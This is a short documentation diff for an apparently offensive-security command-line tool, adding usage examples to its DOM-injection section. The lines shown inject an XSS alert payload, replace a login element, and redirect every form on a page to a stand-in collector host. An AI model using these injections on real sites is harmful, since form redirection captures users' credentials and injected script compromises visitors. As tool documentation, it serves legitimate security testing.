@@ -557,6 +557,8 @@ pry burp-export --input findings.json --format sarif -o output.sarif  # Export f
 
 ```bash
 pry dom-inject -f page.html --payload '<script>alert(1)</script>'  # Inject payload into HTML file
+pry dom-inject -f page.html --type replace_element --selector '#login' --payload '<b>x</b>'  # Replace an element
+pry dom-inject -f page.html --type modify_form --payload https://collector.test/  # Point every form elsewhere
 ```
 
 ### OOB Testing (Interactsh)
